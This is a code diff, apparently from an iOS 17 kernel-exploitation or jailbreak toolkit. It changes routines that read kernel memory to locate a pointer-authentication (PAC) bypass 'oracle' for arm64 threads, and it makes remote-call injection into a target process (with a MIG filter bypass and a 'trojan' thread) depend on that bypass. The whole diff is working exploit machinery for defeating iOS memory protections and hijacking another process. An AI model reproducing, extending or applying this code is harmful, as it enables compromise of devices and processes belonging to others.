@@ -761,15 +761,16 @@ static bool rc_prepare_ios17_pac_bridge(uint64_t selfThreadAddr, uint64_t selfTh
         return false;
     }
 
-    char diagSummary[320];
+    char diagSummary[360];
     size_t dPos = 0;
     diagSummary[0] = '\0';
 
     uint32_t singleOff[8] = {0};
     uint32_t singleMask[8] = {0};
     int nSingle = 0;
+    int oracleTries = 0;
 
-    for (uint32_t off = 0x50U; off < 0x280U; off += 4U) {
+    for (uint32_t off = 0x40U; off < 0x450U; off += 4U) {
         if (rc_is_known_thread_slot(off)) continue;
         uint64_t sq1 = kread64(selfThreadAddr + (off & ~7ULL));
         uint64_t sq2 = kread64(selfThreadAddr2 + (off & ~7ULL));
@@ -779,16 +780,21 @@ static bool rc_prepare_ios17_pac_bridge(uint64_t selfThreadAddr, uint64_t selfTh
         uint32_t sw1 = kread32(selfThreadAddr + off);
         uint32_t sw2 = kread32(selfThreadAddr2 + off);
         uint32_t tw  = kread32(targetThreadAddr + off);
-        if (sw1 != sw2 || sw1 == tw || sw1 >= 0x10000U || tw >= 0x10000U) continue;
+        if (sw1 != sw2 || sw1 == tw) continue;
 
         uint32_t clearMask = sw1 & ~tw;
-        if (clearMask != 0 && pac_probe_ios17_slot_with_mask(off, clearMask)) {
-            RC_DIAG("iOS17 arm64 PAC oracle active off=0x%x mask=0x%x (sw=0x%x tw=0x%x)",
-                    off, clearMask, sw1, tw);
-            return true;
+        bool smallFlags = (sw1 < 0x10000U && tw < 0x10000U);
+        bool fewClearBits = (clearMask != 0 && __builtin_popcount(clearMask) <= 2);
+        if (clearMask != 0 && (smallFlags || fewClearBits) && oracleTries < 12) {
+            oracleTries++;
+            if (pac_probe_ios17_slot_with_mask(off, clearMask)) {
+                RC_DIAG("iOS17 arm64 PAC oracle active off=0x%x mask=0x%x (sw=0x%x tw=0x%x)",
+                        off, clearMask, sw1, tw);
+                return true;
+            }
         }
-        if (clearMask != 0 && (clearMask & (clearMask - 1U)) == 0 && (sw1 & ~clearMask) == tw &&
-            nSingle < 8) {
+        if (clearMask != 0 && __builtin_popcount(clearMask) == 1 && (sw1 & ~clearMask) == tw &&
+            off >= 0x74U && off < 0x200U && nSingle < 8) {
             singleOff[nSingle] = off;
             singleMask[nSingle] = clearMask;
             nSingle++;
@@ -808,7 +814,26 @@ static bool rc_prepare_ios17_pac_bridge(uint64_t selfThreadAddr, uint64_t selfTh
         return true;
     }
 
-    RC_DIAG("iOS17 arm64 PAC bridge unresolved (ctx=0x%x single=%d diffs=[%s])",
+    uint64_t sTro = thread_get_t_tro(selfThreadAddr);
+    uint64_t tTro = thread_get_t_tro(targetThreadAddr);
+    if (is_kaddr_valid(sTro) && is_kaddr_valid(tTro) && dPos + 24 < sizeof(diagSummary)) {
+        int n = snprintf(diagSummary + dPos, sizeof(diagSummary) - dPos, " | tro:");
+        if (n > 0) dPos += (size_t)n;
+        for (uint32_t off = 0; off < 0x60U && dPos + 28 < sizeof(diagSummary); off += 4U) {
+            uint64_t sq = kread64(sTro + (off & ~7ULL));
+            uint64_t tq = kread64(tTro + (off & ~7ULL));
+            if (is_kaddr_valid(sq) || is_kaddr_valid(tq)) continue;
+            uint32_t sw = kread32(sTro + off);
+            uint32_t tw = kread32(tTro + off);
+            if (sw != tw && sw < 0x10000U && tw < 0x10000U) {
+                int m = snprintf(diagSummary + dPos, sizeof(diagSummary) - dPos,
+                                 " %x:%x/%x", off, sw, tw);
+                if (m > 0) dPos += (size_t)m;
+            }
+        }
+    }
+
+    RC_DIAG("iOS17 PAC bridge unresolved (ctx=0x%x s=%d %s)",
             off_thread_machine_contextdata, nSingle, diagSummary);
     return false;
 }
@@ -2916,7 +2941,11 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
     }
     uint64_t currThread = firstThread;
 
-    (void)rc_prepare_ios17_pac_bridge(selfThreadAddr, dummyThreadAddr, firstThread);
+    if (!rc_prepare_ios17_pac_bridge(selfThreadAddr, dummyThreadAddr, firstThread)) {
+        remote_call_note_init_failure(RemoteCallInitFailureOther, targetPid);
+        destroy_remote_call();
+        return -1;
+    }
 
     g_RC_trojanThreadAddr = 0;
 
